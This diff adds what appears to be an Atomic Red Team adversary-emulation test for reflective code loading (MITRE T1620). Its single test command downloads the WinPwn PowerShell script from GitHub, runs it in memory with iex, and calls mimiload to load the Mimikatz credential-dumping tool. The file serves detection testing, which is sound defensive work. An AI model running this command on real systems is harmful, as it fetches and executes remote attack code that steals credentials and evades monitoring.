@@ -1,0 +1,13 @@
+{
+  "ID": "T1620",
+  "Title": "Reflective Code Loading",
+  "Description": "Adversaries load executable code directly into the memory of a process without using normal Windows process loading APIs, evading detections that rely on monitoring file-based execution.",
+  "atomic_tests": [
+    {
+      "title": "WinPwn - Reflectively load Mimik@tz into memory",
+      "auto_generated_guid": "56b9589c-9170-4682-8c3d-33b86ecb5119",
+      "description": "Downloads and runs WinPwn's mimiload function to reflectively load Mimikatz directly into memory.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nmimiload -consoleoutput -noninteractive\n"
+    }
+  ]
+}
